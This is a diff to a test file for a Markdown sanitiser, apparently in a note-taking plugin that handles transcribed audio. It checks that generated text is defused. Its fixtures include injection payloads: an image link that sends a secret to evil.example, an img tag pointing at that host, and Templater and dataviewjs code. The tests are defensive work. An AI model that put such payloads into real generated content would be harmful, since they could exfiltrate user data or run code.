@@ -3,6 +3,7 @@ import assert from 'node:assert/strict';
 
 import {
 	applyTemplate,
+	audioEmbed,
 	buildMultipart,
 	calloutBlock,
 	formatDiarizedSegments,
@@ -16,6 +17,7 @@ import {
 	recordedMs,
 	responseHasSpeakers,
 	sanitizeFileName,
+	sanitizeGenerated,
 	sanitizeTitle,
 	splitReasoning,
 	stripCodeFences,
@@ -282,4 +284,40 @@ test('tags keep other scripts and emoji; numbers alone are not tags', () => {
 	assert.equal(normalizeTag('2026'), '');
 	assert.equal(normalizeTag('y2026'), 'y2026');
 	assert.equal(normalizeTag('a#b.c!'), 'abc');
+});
+
+test('sanitizeGenerated: nothing in generated text loads, renders or runs', () => {
+	const cases: [string, string][] = [
+		['![](https://evil.example/?d=secret)', '! [](https://evil.example/?d=secret)'],
+		['![x][ref] and ![[Private]]', '! [x][ref] and ! [[Private]]'],
+		['<img src="https://evil.example">', '< img src="https://evil.example">'],
+		['</div><!-- x --><%* tp.x() %>', '< /div>< !-- x -->< %* tp.x() %>'],
+		['```dataviewjs\nx\n```', '```text\nx\n```'],
+		['> - ~~~ {python}\n', '> - ~~~ text\n'],
+		['```mermaid\n', '```text\n'],
+		['`$= dv.x()` and ` = this.x`', '`\\$= dv.x()` and ` \\= this.x`'],
+	];
+	for (const [input, expected] of cases) {
+		assert.equal(sanitizeGenerated(input), expected);
+		// Applying it again must change nothing.
+		assert.equal(sanitizeGenerated(expected), expected);
+	}
+});
+
+test('sanitizeGenerated: ordinary Markdown is untouched', () => {
+	const text = [
+		'# Title',
+		'- [ ] task, 3 < 5 and a <- b',
+		'> [!note] callout with a [link](https://example.com) and <https://example.com/a?b=c>',
+		'[[Note]] costs `x = 1`! Done!',
+		'```bash\n# install\n```',
+		'```\nplain\n```',
+	].join('\n');
+	assert.equal(sanitizeGenerated(text), text);
+});
+
+test('audioEmbed: a path a wikilink cannot hold becomes an encoded Markdown embed', () => {
+	assert.equal(audioEmbed('Audio/2026-01-01 a.webm'), '![[Audio/2026-01-01 a.webm]]');
+	assert.equal(audioEmbed('Calls/Client #3 (a).m4a'), '![](Calls/Client%20%233%20%28a%29.m4a)');
+	assert.equal(audioEmbed('Calls/50% [x].m4a'), '![](Calls/50%25%20%5Bx%5D.m4a)');
 });
